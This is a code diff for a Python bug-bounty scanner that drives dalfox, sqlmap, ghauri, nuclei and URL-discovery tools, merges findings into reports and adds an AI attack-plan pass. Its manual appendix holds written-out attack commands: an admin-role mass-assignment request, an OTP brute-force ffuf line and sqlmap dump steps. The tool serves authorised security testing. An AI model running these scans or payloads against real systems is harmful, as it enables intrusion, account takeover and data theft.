+    set of CVE ids whose template actually MATCHED (confirmed present on target).
+    Empty set = none fired (or no template exists) → those leads are dropped."""
+    hits: set = set()
+    ids = [c.upper() for c in dict.fromkeys(cve_ids)
+           if re.match(r"(?i)^CVE-\d{4}-\d+$", c or "")]
+    if not ids:
+        return hits
+    nuclei_path = subprocess.run(["which", "nuclei"], capture_output=True, text=True).stdout.strip()
+    if not nuclei_path:
+        return hits
+    fd, out_path = tempfile.mkstemp(suffix=".jsonl", prefix="nuclei_cve_confirm_")
+    os.close(fd)
+    out_file = Path(out_path)
+    cmd = [nuclei_path, "-u", target, "-id", ",".join(ids),
+           "-jsonl", "-o", str(out_file), "-silent",
+           "-rl", str(int(HTTP_CFG["rate"]) or 50), "-c", str(HTTP_CFG["threads"])]
+    try:
+        subprocess.run(cmd, timeout=600, capture_output=True)
+        if out_file.exists():
+            for line in out_file.read_text().splitlines():
+                try:
+                    tid = json.loads(line).get("template-id", "") or ""
+                except Exception:
+                    continue
+                m = re.search(r"(?i)CVE-\d{4}-\d+", tid)
+                if m:
+                    hits.add(m.group(0).upper())
+    except Exception:
+        pass
+    finally:
+        try:
+            out_file.unlink()
+        except OSError:
+            pass
+    return hits
+
 def parse_dalfox_output(text: str, min_confidence: float = 0.8) -> list:
     findings = []
     block_re = re.compile(r'\((\d+)\)\s+(\S+)\s+\[(\w+)\]\s*\n.*?url\s*:\s*(\S+)\s*\n.*?context\s*:\s*(\S+)\s*\n.*?payload\s*:\s*(.+?)\s*\n.*?confidence\s*:\s*([\d.]+)', re.DOTALL)
@@ -3292,6 +3811,185 @@ def parse_dalfox_output(text: str, min_confidence: float = 0.8) -> list:
             "command":f"# PoC: {info['poc_urls'][0] if info['poc_urls'] else info['url']}",
             "remediation":"Sanitise param values before DOM insertion; use textContent; enforce strict CSP"})
     return findings
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  EXTERNAL SCANNER ORCHESTRATION — actually RUN the best-in-class tools at full
+#  capability (not a Python re-implementation), parse their output into findings.
+#  dalfox (WAF-evasion + DOM mining + blind), sqlmap, ghauri. Each runs only if
+#  installed; otherwise the native detectors still cover the basics.
+# ══════════════════════════════════════════════════════════════════════════════
+def run_dalfox(urls: list, oob: str = "", active: bool = False, min_conf: float = 0.0) -> list:
+    """Run dalfox at FULL capability over the discovered parameter surface:
+    DOM mining (--mining-dom), deep DOM XSS (--deep-domxss), WAF evasion
+    (--waf-evasion), and blind XSS to our OAST (-b) when a listener is up.
+    Parses dalfox's JSON PoCs into findings (verified PoCs → confirmed)."""
+    exe = shutil.which("dalfox")
+    urls = [u for u in dict.fromkeys(urls or []) if u.startswith("http")][:30]
+    if not exe or not urls:
+        return []
+    fd, outp = tempfile.mkstemp(suffix=".json", prefix="dalfox_"); os.close(fd)
+    cmd = [exe, "pipe", "--format", "json", "--silence", "--no-color", "--no-spinner",
+           "--mining-dom", "--deep-domxss", "--waf-evasion", "--worker", "40",
+           "--timeout", "10", "-o", outp]
+    if oob:
+        cmd += ["-b", oob]
+    try:
+        subprocess.run(cmd, input=("\n".join(urls)).encode(),
+                       capture_output=True, timeout=1200)
+    except Exception:
+        try: os.remove(outp)
+        except Exception: pass
+        return []
+    data = ""
+    try:
+        data = open(outp, "r", errors="replace").read()
+    except Exception:
+        pass
+    finally:
+        try: os.remove(outp)
+        except Exception: pass
+    try:
+        arr = json.loads(data) if data.strip() else []
+    except Exception:
+        return parse_dalfox_output(data, 0.0)   # fallback to the legacy text parser
+    findings, seen = [], set()
+    for o in (arr if isinstance(arr, list) else []):
+        if not isinstance(o, dict):
+            continue
+        param = o.get("param") or o.get("inject_type") or "?"
+        poc = o.get("data") or o.get("poc") or ""
+        itype = o.get("inject_type") or o.get("type") or "XSS"
+        vtype = (o.get("type") or "").upper()          # V=verified, R=reflected, G=grep
+        sev = (o.get("severity") or ("High" if vtype == "V" else "Medium")).title()
+        if sev not in ("Critical", "High", "Medium", "Low", "Info"):
+            sev = "Medium"
+        key = (param, poc[:90])
+        if key in seen:
+            continue
+        seen.add(key)
+        verdict = "yes" if vtype == "V" else "manual"
+        findings.append({
+            "severity": sev, "category": "xss-dalfox",
+            "title": f"XSS (dalfox{'·verified' if vtype=='V' else ''}) — param '{param}' [{itype}]",
+            "url": (poc.split("?")[0] if poc else urls[0]),
+            "evidence": f"dalfox PoC: {poc[:220]}" + (f" | {o.get('cwe')}" if o.get("cwe") else ""),
+            "exploit": {"verdict": verdict,
+                "impact": "Reflected/DOM XSS triggered by dalfox." if vtype == "V"
+                          else "Reflection/sink reported by dalfox — confirm in a browser.",
+                "steps": [f"curl -s '{poc}'" if poc else f"dalfox url '{urls[0]}' --deep-domxss"]},
+            "command": f"dalfox url '{urls[0]}' --mining-dom --deep-domxss --waf-evasion"
+                       + (f" -b {oob}" if oob else ""),
+            "remediation": "Context-aware output encoding; strict CSP; avoid dangerous DOM sinks (innerHTML/eval)."})
+    return findings
+
+
+def run_sqlmap(urls: list, active: bool = False) -> list:
+    """Run sqlmap on parameterised URLs (active only — it is intrusive). Reports a
+    CONFIRMED sqli when sqlmap says a parameter is injectable."""
+    exe = shutil.which("sqlmap")
+    urls = [u for u in dict.fromkeys(urls or []) if u.startswith("http") and "?" in u][:8]
+    if not exe or not active or not urls:
+        return []
+    findings = []
+    for u in urls:
+        cmd = [exe, "-u", u, "--batch", "--level", "2", "--risk", "2", "--random-agent",
+               "--smart", "--technique", "BEUST", "--timeout", "15", "--retries", "1",
+               "--disable-coloring", "-v", "0"]
+        try:
+            r = subprocess.run(cmd, capture_output=True, text=True, timeout=900)
+        except Exception:
+            continue
+        out = (r.stdout or "") + (r.stderr or "")
+        if re.search(r"is vulnerable|following injection point|back-end DBMS", out, re.I):
+            params = list(dict.fromkeys(re.findall(r"Parameter:\s*([^\s(]+)", out)))
+            dbms_m = re.search(r"back-end DBMS:\s*(.+)", out)
+            dbms = dbms_m.group(1).strip()[:60] if dbms_m else ""
+            findings.append({
+                "severity": "Critical", "category": "sqli",
+                "title": f"SQL injection confirmed by sqlmap{(' — ' + params[0]) if params else ''}",
+                "url": u,
+                "evidence": f"sqlmap confirmed an injection point{f'; DBMS: {dbms}' if dbms else ''}"
+                            f"{'; params: ' + ', '.join(params) if params else ''}.",
+                "exploit": {"verdict": "yes", "impact": "Database injection confirmed by sqlmap.",
+                    "steps": [f"sqlmap -u '{u}' --batch --dbs   # then --dump the in-scope data only"]},
+                "command": f"sqlmap -u '{u}' --batch --level 2 --risk 2 --random-agent",
+                "remediation": "Use parameterised queries / prepared statements; least-privilege DB account."})
+    return findings
+
+
+def run_ghauri(urls: list, active: bool = False) -> list:
+    """Run ghauri (fast SQLi) on parameterised URLs (active only)."""
+    exe = shutil.which("ghauri")
+    urls = [u for u in dict.fromkeys(urls or []) if u.startswith("http") and "?" in u][:8]
+    if not exe or not active or not urls:
+        return []
+    findings = []
+    for u in urls:
+        try:
+            r = subprocess.run([exe, "-u", u, "--batch", "--level", "2"],
+                               capture_output=True, text=True, timeout=600)
+        except Exception:
+            continue
+        out = (r.stdout or "") + (r.stderr or "")
+        if re.search(r"is vulnerable|injectable|parameter .* is vulnerable", out, re.I):
+            findings.append({
+                "severity": "Critical", "category": "sqli",
+                "title": "SQL injection confirmed by ghauri",
+                "url": u,
+                "evidence": "ghauri reported the parameter injectable.",
+                "exploit": {"verdict": "yes", "impact": "Database injection confirmed by ghauri.",
+                    "steps": [f"ghauri -u '{u}' --batch --dbs"]},
+                "command": f"ghauri -u '{u}' --batch --level 2",
+                "remediation": "Use parameterised queries / prepared statements."})
+    return findings
+
+
+def enrich_urls_with_tools(domain: str, base_url: str, cap: int = 3000) -> tuple:
+    """Pull URLs from the real discovery tools when installed — gau, waybackurls,
+    katana (light crawl) — so the injection/dalfox surface is as wide as the
+    stand-alone tools would find. Returns (urls, ran)."""
+    urls, ran = set(), []
+    def _run(cmd, stdin=None, timeout=180):
+        try:
+            r = subprocess.run(cmd, input=stdin, capture_output=True, text=True, timeout=timeout)
+            return (r.stdout or "")
+        except Exception:
+            return ""
+    if shutil.which("gau"):
+        ran.append("gau")
+        for ln in _run(["gau", "--threads", "5", "--subs", domain]).splitlines():
+            if ln.startswith("http"): urls.add(ln.strip())
+    if shutil.which("waybackurls"):
+        ran.append("waybackurls")
+        for ln in _run(["waybackurls", domain], timeout=120).splitlines():
+            if ln.startswith("http"): urls.add(ln.strip())
+    if shutil.which("katana"):
+        ran.append("katana")
+        for ln in _run(["katana", "-u", base_url, "-jc", "-silent", "-d", "2",
+                        "-timeout", "10"], timeout=240).splitlines():
+            if ln.startswith("http"): urls.add(ln.strip())
+    # keep the parameterised ones first (they're what injection needs)
+    out = [u for u in urls if "?" in u and "=" in u.split("?", 1)[1]]
+    out += [u for u in urls if u not in out]
+    return out[:cap], ran
+
+
+def run_external_injection(urls: list, oob: str = "", active: bool = False,
+                           min_conf: float = 0.8) -> tuple:
+    """Drive the installed external scanners. Returns (findings, ran) where `ran`
+    is the list of tools that actually executed (for the status line)."""
+    findings, ran = [], []
+    if shutil.which("dalfox"):
+        ran.append("dalfox")
+        findings += run_dalfox(urls, oob=oob, active=active, min_conf=min_conf)
+    if active and shutil.which("sqlmap"):
+        ran.append("sqlmap")
+        findings += run_sqlmap(urls, active=active)
+    if active and shutil.which("ghauri"):
+        ran.append("ghauri")
+        findings += run_ghauri(urls, active=active)
+    return findings, ran
+
 
 def parse_nuclei_jsonl(text: str) -> list:
     findings, seen = [], set()
@@ -4067,6 +4765,11 @@ FRAMEWORK_MAP = {
     "rce":                 ("T1059 Command & Scripting",        "A03:2021 Injection",               "WSTG-INPV-12"),
     "nosqli":              ("T1190 Exploit Public-Facing App",  "A03:2021 Injection",               "WSTG-INPV-05"),
     "access-bypass":       ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
+    "missing-authz":       ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-01"),
+    "api-surface":         ("T1595 Active Scanning",            "A01:2021 Broken Access Control",   "WSTG-CONF-06"),
+    "broken-auth":         ("T1190 Exploit Public-Facing App",  "API2:2023 Broken Authentication",  "WSTG-ATHN-04"),
+    "authz-bypass":        ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
+    "mass-assignment":     ("T1190 Exploit Public-Facing App",  "API3:2023 Broken Object Property",  "WSTG-INPV-18"),
     "cve-feed":            ("T1595.002 Vulnerability Scanning", "A06:2021 Vulnerable Components",   "WSTG-INFO-09"),
 }
 
@@ -4437,6 +5140,100 @@ def generate_markdown(result: ScanResult, out_path: Path):
 
 def generate_json(result: ScanResult, out_path: Path):
     out_path.write_text(json.dumps(asdict(result), indent=2, ensure_ascii=False), encoding="utf-8")
+
+
+def combine_reports(src_dir: Path, out_dir: Path, stem: str,
+                    html: bool = True, sarif: bool = False, only: list = None,
+                    ai: tuple = None):
+    """Merge *.json scan reports in src_dir into ONE combined report.
+    Findings are tagged with their host and de-duplicated; recon lists are unioned.
+    FP policy is inherited from the source reports (run per-host with --confirmed-only).
+    `only` = list of file stems to include (others ignored) — so an EVERYTHING run
+    merges exactly its own output, not stale reports in the dir.
+    `ai` = (provider, model): run ONE AI pass (triage + plan + deep analysis) over the
+    COMBINED findings, so the report shows a single stitched analysis — not per-host."""
+    out_dir.mkdir(parents=True, exist_ok=True)
+    only_set = set(only or [])
+    files = sorted(p for p in src_dir.glob("*.json")
+                   if not p.name.startswith(stem) and "combined" not in p.name
+                   and (not only_set or p.stem in only_set))
+    if not files:
+        RAW.print(f"  [yellow]No *.json reports found in {src_dir}[/yellow]"
+                  if HAS_RICH else f"  No *.json reports found in {src_dir}")
+        return
+    merged = ScanResult(target="")
+    hosts, seen = [], set()
+    subs, lives, eps, params = set(), [], set(), set()
+    waf, ai_parts, plan_parts = {}, [], []
+    for fp in files:
+        try:
+            data = json.loads(fp.read_text(encoding="utf-8"))
+        except Exception:
+            continue
+        host = data.get("target") or fp.stem
+        if host not in hosts:
+            hosts.append(host)
+        subs.update(data.get("subdomains") or [])
+        for lh in (data.get("live_hosts") or []):
+            if lh not in lives: lives.append(lh)
+        eps.update(data.get("endpoints") or [])
+        params.update(data.get("parameters") or [])
+        waf.update(data.get("waf_detected") or {})
+        if data.get("ai_analysis"):
+            ai_parts.append(f"### {host}\n\n{data['ai_analysis']}")
+        if data.get("ai_plan"):
+            plan_parts.append(f"### {host}\n\n{data['ai_plan']}")
+        for f in (data.get("findings") or []):
+            f = dict(f)
+            f["host"] = host
+            key = (host, f.get("category"), f.get("title"), f.get("url"))
+            if key in seen:
+                continue
+            seen.add(key)
+            # make the host obvious in the single report
+            if host and host not in (f.get("title") or ""):
+                f["title"] = f"[{host}] {f.get('title','')}".strip()
+            merged.findings.append(f)
+    merged.target = f"{len(hosts)} hosts — " + ", ".join(hosts)
+    merged.subdomains = sorted(subs)
+    merged.live_hosts = lives
+    merged.endpoints = sorted(eps)
+    merged.parameters = sorted(params)
+    merged.waf_detected = waf
+    merged.ai_analysis = ("\n\n---\n\n".join(ai_parts)) if ai_parts else ""
+    merged.ai_plan = ("\n\n---\n\n".join(plan_parts)) if plan_parts else ""
+    sev = lambda s: sum(1 for f in merged.findings if f.get("severity") == s)
+    merged.summary = {"total": len(merged.findings), "critical": sev("Critical"),
+                      "high": sev("High"), "medium": sev("Medium"),
+                      "low": sev("Low"), "passed": 0}
+    # ONE AI pass over the COMBINED findings (triage + plan + deep analysis), so the
+    # final report carries a single stitched analysis rather than per-host fragments.
+    if ai and merged.findings:
+        provider, model = ai
+        RAW.print(f"\n[bold magenta]▶ AI analysis over the combined result ({provider}/{model})…[/bold magenta]"
+                  if HAS_RICH else f"\n> AI analysis over combined result ({provider}/{model})…")
+        try:
+            merged.ai_triage = run_ai_triage(merged.findings, provider, model, "Medium")
+        except Exception:
+            pass
+        try:
+            merged.ai_plan = ai_attack_plan(merged.target, merged.findings, provider, model)
+        except Exception:
+            pass
+        try:
+            merged.ai_analysis = ai_deep_analysis(merged, provider, model)
+        except Exception:
+            pass
+        ui._clear_status()
+    md = out_dir / f"{stem}.md"
+    generate_markdown(merged, md)
+    generate_json(merged, out_dir / f"{stem}.json")
+    RAW.print(f"\n📄 Combined report ({len(hosts)} hosts, {len(merged.findings)} findings): {md}")
+    if html:
+        generate_html(merged, out_dir / f"{stem}.html")
+        RAW.print(f"📄 HTML    : {out_dir / (stem + '.html')}")
+    if sarif:
+        generate_sarif(merged, out_dir / f"{stem}.sarif")
 
 # SARIF severity → level mapping (code-scanning ingestion).
 _SARIF_LEVEL = {"Critical": "error", "High": "error",
@@ -5002,13 +5799,19 @@ def verify_finding(f: dict, domain: str):
     if verdict == "no":
         return ("rejected", "verdict", "detector marked it not reportable on its own")
 
-    # SSRF: if we own the OOB listener, a callback for this finding's token = proof
+    # ANY finding carrying an OOB token: a real callback to OUR listener is machine-proof.
+    # Covers blind SSRF / RCE (command-injection battery) / XXE uniformly — zero-FP.
+    token = f.get("oob_token")
+    if token and OOB.enabled:
+        if OOB.hit(token):
+            return ("confirmed", "oob-callback",
+                    f"our OAST listener received a callback for token {token} — {cat.upper()} confirmed out-of-band")
+        if cat in ("ssrf", "rce", "xxe", "cmdi"):
+            return ("rejected", "no-oob",
+                    "no callback reached our OAST listener — blind-only, treat as not exploitable")
+
+    # SSRF without our own listener: fall back to detector verdict / manual OOB
     if cat == "ssrf":
-        token = f.get("oob_token")
-        if OOB.enabled and token:
-            if OOB.hit(token):
-                return ("confirmed", "oob-callback", f"our OAST listener received a callback for token {token} — SSRF confirmed")
-            return ("rejected", "no-oob", "no callback reached our OAST listener — not exploitable (or filtered)")
         if verdict == "yes":
             return ("confirmed", "detector-confirmed", "actively confirmed at detection")
         return ("review", "needs-oob", "OOB probe dispatched — check your interactsh/OAST listener for the token")
@@ -5063,6 +5866,15 @@ def verify_finding(f: dict, domain: str):
 
     # 3) everything else
     if cat == "cve-feed":
+        m = re.search(r"(?i)CVE-\d{4}-\d+", f.get("title") or "")
+        cid = m.group(0).upper() if m else ""
+        if _CVE_NUCLEI_RAN and cid and cid in _CVE_NUCLEI_HITS:
+            return ("confirmed", "nuclei",
+                    f"nuclei fired the {cid} template against the live target — vulnerable")
+        if _CVE_NUCLEI_RAN:
+            return ("rejected", "nuclei-miss",
+                    f"auto-tested with nuclei — no template matched {cid or 'this CVE'} on the "
+                    "target → not present / not this version")
         return ("rejected", "speculative", "tech-name CVE match only — not version-confirmed; don't report as-is")
     if cat == "access-bypass":
         return ("review", "needs-manual", "ACL/403-bypass candidate — confirm the protected function is actually reached")
@@ -5082,6 +5894,21 @@ def run_verification(findings: list, domain: str) -> list:
     if OOB.enabled and any(f.get("oob_token") for f in findings):
         ui.progress("waiting for OOB callbacks to settle on the OAST listener…")
         OOB.settle(12)
+    # v5.9.1: actually TEST cve-feed leads with nuclei; keep only real hits.
+    global _CVE_NUCLEI_HITS, _CVE_NUCLEI_RAN
+    cve_ids = []
+    for f in findings:
+        if (f.get("category") or "").lower() == "cve-feed":
+            m = re.search(r"(?i)CVE-\d{4}-\d+", f.get("title") or "")
+            if m:
+                cve_ids.append(m.group(0).upper())
+    if cve_ids:
+        ui.progress(f"auto-testing {len(set(cve_ids))} CVE lead(s) with nuclei templates…")
+        try:
+            _CVE_NUCLEI_HITS = confirm_cves_with_nuclei(f"https://{domain}", cve_ids)
+        except Exception:
+            _CVE_NUCLEI_HITS = set()
+        _CVE_NUCLEI_RAN = True
     for i, f in enumerate(findings, 1):
         ui.progress(f"verifying {i}/{total}: {(f.get('title') or f.get('category') or '')[:48]}")
         try:
@@ -5273,6 +6100,7 @@ def run_ai_triage(findings: list, provider: str, model: str, min_sev: str = "Med
     cutoff = order.get(min_sev, 2)
     queue = [f for f in findings if order.get(f.get("severity","Info"),4) <= cutoff]
     results = []
+    ui.phase("AI Triage")   # own the status label so it isn't the stale "Verification…"
     for i, f in enumerate(queue, 1):
         console.print(f"  [{i}/{len(queue)}] triaging: {(f.get('title') or 'finding')[:60]}"
                       if not HAS_RICH else f"  [dim][{i}/{len(queue)}][/dim] {(f.get('title') or 'finding')[:60]}")
@@ -5426,6 +6254,25 @@ def print_tool_audit(rows: list):
         RAW.print(f"\nExternal tools: {len(present)} installed, {len(missing)} missing")
         for r in present: RAW.print(f"  ✓ {r['tool']} ({r['category']})")
         for r in missing: RAW.print(f"  ✗ {r['tool']} — install: {r['install']}")
+
+
+def print_tool_summary(rows: list):
+    """One-line tool status at startup (the full per-tool list is only shown with
+    an explicit --tools). Names the missing ones + how to auto-install."""
+    present = [r for r in rows if r["installed"]]
+    missing = [r for r in rows if not r["installed"]]
+    ui._clear_status()
+    n, total = len(present), len(rows)
+    if not missing:
+        RAW.print(f"[green]🧰 Tools {n}/{total} ready[/green]" if HAS_RICH
+                  else f"Tools {n}/{total} ready")
+        return
+    names = ", ".join(r["tool"] for r in missing[:8]) + ("…" if len(missing) > 8 else "")
+    if HAS_RICH:
+        RAW.print(f"[yellow]🧰 Tools {n}/{total} ready[/yellow] [dim]— missing: {names}[/dim]  "
+                  f"[dim](run [bold]--install-missing[/bold] to auto-install, or --tools for the full list)[/dim]")
+    else:
+        RAW.print(f"Tools {n}/{total} ready — missing: {names} (run --install-missing, or --tools for details)")
 
 
 def _go_bin_dir() -> str:
@@ -5716,10 +6563,250 @@ cookie flags alone.
 """
 
 
+def _residual_manual_md(result: "ScanResult", domain: str, base_url: str) -> str:
+    """The SHORT by-hand appendix for the single report: only the checks the
+    scanner cannot safely automate itself — they need YOUR authenticated test
+    accounts (writes, MFA/session logic, cross-account proof). Everything else in
+    the old playbook is now executed automatically by the scan."""
+    eps = [e for e in (result.endpoints or []) if "/api/" in e][:12]
+    ep_list = "\n".join(f"- `{e}`" for e in eps) or "- (none discovered)"
+    return f"""---
+
+## 🔑 Remaining by-hand checks (need YOUR test accounts) — {domain}
+
+> The scan already auto-tested missing-authz, broken-auth (forged token), 401/403
+> bypass, BOLA/ID-enumeration, SSRF, SSTI, SQLi and the OOB command-injection
+> battery. These last items need two real accounts / a write you must authorise,
+> so they stay manual by design (the scanner never fires blind writes).
+
+**Mass-assignment (write):** for each writable object, add a privileged field and re-read:
+```bash
+curl -s -X PATCH '{base_url}/api/<object>' -H 'Authorization: <you>' \\
+  -H 'Content-Type: application/json' -d '{{"role":"admin","is_admin":true}}'   # then GET it back
+```
+**Cross-account IDOR/BOLA proof:** re-run the scan with `--auth-a` and `--auth-b`
+(two of your accounts) to auto-diff; or by hand swap account-B's object id into an
+account-A request and confirm A sees B's data.
+
+**Auth / MFA / rate-limit (your own accounts):**
+- MFA skip — after user+pass, request `/dashboard` directly, skipping `/mfa/verify`.
+- OTP / token brute — `ffuf -w <(seq -w 000000 999999) -u {base_url}/api/verify-otp -X POST -d '{{"otp":"FUZZ"}}' -fc 400,429 -t 5`
+- Password-reset — host-header injection into the reset link; token reuse / no-expiry.
+
+**API endpoints worth manual review:**
+{ep_list}
+
+*Never submit alone: missing headers, SPF/DKIM/DMARC, GraphQL introspection, version
+banners w/o a working CVE, clickjacking on non-sensitive pages, CORS `*` w/o creds,
+self-XSS, open-redirect w/o an ATO chain.*
+"""
+
+
 def generate_manual_playbook(result: "ScanResult", domain: str, base_url: str,
                              scan_urls: list, tool_rows: list, out_path: Path):
     out_path.write_text(_manual_md(result, domain, base_url, scan_urls, tool_rows),
                         encoding="utf-8")
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  INTERACTIVE MENU — run the script with no args (or --menu) for a guided TUI.
+#  Presets at the top, "EVERYTHING" at the bottom, plus a custom module picker.
+# ══════════════════════════════════════════════════════════════════════════════
+_MENU_PRESETS = [
+    # key, icon, title, blurb, builder(host)->extra argv (host added by caller)
+    ("1", "🛰", "Passive recon",  "read-only OSINT — no probes sent",                 ["--profile", "passive"]),
+    ("2", "🛡", "Safe scan",      "default modules, no active injection",             ["--profile", "safe"]),
+    ("3", "💥", "Aggressive",     "all modules + active injection",                   ["--profile", "aggressive"]),
+    ("4", "🔥", "EVERYTHING",     "redteam · confirmed-only · AI · OOB · 1 report",   ["__EVERYTHING__"]),
+]
+
+def _ask(prompt, default=""):
+    try:
+        suffix = f" [dim]({default})[/dim]" if (default and HAS_RICH) else (f" ({default})" if default else "")
+        RAW.print(f"[bold cyan]?[/bold cyan] {prompt}{suffix}" if HAS_RICH else f"? {prompt}{suffix}")
+        v = input("  > ").strip()
+        return v or default
+    except (EOFError, KeyboardInterrupt):
+        return default
+
+def _ask_yn(prompt, default=False):
+    d = "Y/n" if default else "y/N"
+    v = _ask(f"{prompt} [{d}]", "").lower()
+    if not v:
+        return default
+    return v[0] == "y"
+
+def _menu_banner():
+    if HAS_RICH:
+        RAW.print(Panel(f"[bold cyan]{_BANNER_ART}[/bold cyan]\n"
+                        f"[dim]v{VERSION}[/dim]  [bold]recon · scan · AI-triage[/bold]  "
+                        f"[dim]— authorised targets only[/dim]",
+                        border_style="cyan", padding=(1, 3), title="[bold]bounty_recon[/bold]",
+                        subtitle="[dim]interactive mode[/dim]"))
+    else:
+        RAW.print(_BANNER_ART)
+        RAW.print(f"v{VERSION}  recon · scan · AI-triage — authorised targets only\n")
+
+def _menu_table():
+    if HAS_RICH:
+        t = RichTable(show_header=True, header_style="bold magenta", border_style="dim",
+                      title="[bold]Choose what to run[/bold]", title_justify="left", expand=False)
+        t.add_column("#", style="bold cyan", justify="center", width=3)
+        t.add_column("", width=2)
+        t.add_column("Preset", style="bold", no_wrap=True)
+        t.add_column("What it does", style="dim")
+        for key, icon, title, blurb, _ in _MENU_PRESETS:
+            style = "bold red" if key == "4" else ""
+            t.add_row(key, icon, f"[{style}]{title}[/{style}]" if style else title, blurb)
+        t.add_row("5", "🎛", "Custom…", "pick individual modules yourself")
+        t.add_row("6", "🔎", "Tools audit", "check which external tools are installed")
+        t.add_row("0", "🚪", "Quit", "")
+        RAW.print(t)
+    else:
+        for key, icon, title, blurb, _ in _MENU_PRESETS:
+            RAW.print(f"  {key}) {title:14s} — {blurb}")
+        RAW.print("  5) Custom…   6) Tools audit   0) Quit")
+
+# module key → (flag, label) for the custom picker
+_MENU_MODULES = [
+    ("nuclei", "Nuclei templates"), ("js", "JS secrets/endpoints"), ("s3", "Cloud buckets"),
+    ("graphql", "GraphQL audit"), ("waf", "WAF fingerprint"), ("ssrf", "SSRF"),
+    ("xss", "Reflected XSS"), ("ssti", "SSTI"), ("open_redirect", "Open redirect"),
+    ("idor", "IDOR"), ("lfi_xxe", "LFI/XXE"), ("cache_poison", "Cache poisoning"),
+    ("access_bypass", "403/method bypass"), ("api_exploit", "API auto-exploit"),
+    ("wayback", "Wayback URLs"), ("param_mine", "Param mining"), ("cve", "CVE fingerprint"),
+    ("lib_versions", "Outdated JS libs"), ("deep", "Deep active injection"),
+]
+
+def _collect_common(tokens, everything=False):
+    """Ask the shared post-scan options and append flags to `tokens`."""
+    out_dir = _ask("Output directory", "./reports")
+    tokens += ["--out-dir", out_dir]
+    # AI (local Ollama) — offer only if detected
+    prov, model = ("", "")
+    try:
+        prov, model = ai_detect_provider()
+    except Exception:
+        pass
+    if prov == "ollama" and (_ask_yn(f"AI triage/analysis via local Ollama ({model})?", default=everything)):
+        tokens += ["--ai-triage", "--ai-plan", "--ai-analyze", "--ai-provider", "ollama", "--ai-model", model]
+    if _ask_yn("HTML report?", default=True):
+        tokens += ["--html"]
+    tokens += ["--json"]  # always keep JSON so reports can be combined later
+    if not everything and _ask_yn("Confirmed-only (zero-FP, OOB/diff-proven)?", default=False):
+        tokens += ["--confirmed-only"]
+    if _ask_yn("Restrict to this host only (no subdomain enumeration)?", default=False):
+        tokens += ["--no-subdomains"]
+    return out_dir
+
+def _run_everything_multi(hosts, out_dir, restrict=True):
+    """Orchestrate EVERYTHING across multiple hosts and emit exactly ONE report.
+    Per-host scans run QUIET (output hidden) and write raw JSON into a hidden
+    `.scan_parts/` dir — never surfaced. AI runs ONCE over the COMBINED findings
+    (not per host). Only the final combined report is shown."""
+    prov = model = ""
+    try:
+        prov, model = ai_detect_provider()
+    except Exception:
+        pass
+    use_ai = (prov == "ollama")
+    out = Path(out_dir); out.mkdir(parents=True, exist_ok=True)
+    parts = out / ".scan_parts"; parts.mkdir(parents=True, exist_ok=True)
+    RAW.print((f"[dim]Running EVERYTHING on {len(hosts)} host(s); per-host output hidden, "
+               f"{'AI on the combined result' if use_ai else 'no AI (Ollama not detected)'}.[/dim]")
+              if HAS_RICH else f"Running EVERYTHING on {len(hosts)} host(s) — per-host output hidden.")
+    stems = []
+    for i, h in enumerate(hosts, 1):
+        stem = h.replace(".", "_")
+        stems.append(stem)
+        # per host: confirmed-only JSON into the hidden parts dir; NO per-host AI/HTML
+        cmd = [sys.executable, os.path.abspath(__file__), "-t", h,
+               "--redteam", "--confirmed-only", "--json", "--out-dir", str(parts), "--out", stem]
+        if restrict:
+            cmd.append("--no-subdomains")
+        RAW.print(f"[bold green]▶ [{i}/{len(hosts)}] scanning[/bold green] [bold]{h}[/bold] "
+                  f"[dim](this can take a few minutes)…[/dim]"
+                  if HAS_RICH else f"> [{i}/{len(hosts)}] scanning {h} (a few minutes)…")
+        try:
+            subprocess.run(cmd, capture_output=True, text=True, timeout=7200)
+        except Exception as e:
+            RAW.print(f"  [yellow]! {h}: {e.__class__.__name__}[/yellow]" if HAS_RICH else f"  ! {h}: {e}")
+        # report just this host's finding count, read from its JSON
+        n = "?"
+        try:
+            n = json.loads((parts / f"{stem}.json").read_text()).get("summary", {}).get("total", "?")
+        except Exception:
+            pass
+        RAW.print(f"  [green]✓[/green] {h} — {n} confirmed finding(s)" if HAS_RICH
+                  else f"  done {h} — {n} confirmed finding(s)")
+    # ONE combined report + ONE AI pass over the merged result.
+    RAW.print(f"\n[bold cyan]▶ merging into ONE report + AI analysis…[/bold cyan]"
+              if HAS_RICH else "\n> merging into one report + AI analysis…")
+    combine_reports(parts, out, "combined", html=True, sarif=False, only=stems,
+                    ai=((prov, model) if use_ai else None))
+
+def interactive_menu() -> Optional[list]:
+    """Show the TUI. Returns argv tokens for a single-target run, or None if it
+    already handled everything (combine / multi-host EVERYTHING / quit)."""
+    if not sys.stdin.isatty():
+        return None
+    try:
+        RAW.print("\n")
+        _menu_banner()
+        _menu_table()
+        choice = _ask("Select", "4")
+        if choice == "0":
+            return None
+        # ── Tools audit ──
+        if choice == "6":
+            host = _ask("Target (for org-scoped checks, optional)", "example.com")
+            return ["-t", host, "--profile", "passive", "--tools", "--no-subdomains"]
+        # ── EVERYTHING ── (full redteam + confirmed-only + AI + OOB + one combined report;
+        #   AI auto-enabled and the report is auto-combined — no extra questions.)
+        if choice == "4":
+            raw = _ask("Target host(s) — comma-separated for ONE combined report", "")
+            hosts = [h.strip() for h in raw.split(",") if h.strip()]
+            if not hosts:
+                RAW.print("[yellow]No target given — aborting.[/yellow]" if HAS_RICH else "No target — aborting.")
+                return None
+            out_dir = _ask("Output directory", "./reports")
+            restrict = _ask_yn("Restrict to the given host(s) only (no subdomain enumeration)?", default=True)
+            # multi-host → scan each then auto-combine; single host → one report inline
+            _run_everything_multi(hosts, out_dir, restrict=restrict)
+            return None
+        # ── Custom module picker ──
+        if choice == "5":
+            host = _ask("Target host", "")
+            if not host:
+                return None
+            tokens = ["-t", host]
+            RAW.print("[bold]Toggle modules[/bold] — enter the numbers to enable, space/comma separated:"
+                      if HAS_RICH else "Toggle modules (numbers, space/comma separated):")
+            for i, (_, label) in enumerate(_MENU_MODULES, 1):
+                RAW.print(f"  [cyan]{i:2d}[/cyan]) {label}" if HAS_RICH else f"  {i:2d}) {label}")
+            picked = re.split(r"[\s,]+", _ask("Modules", "").strip())
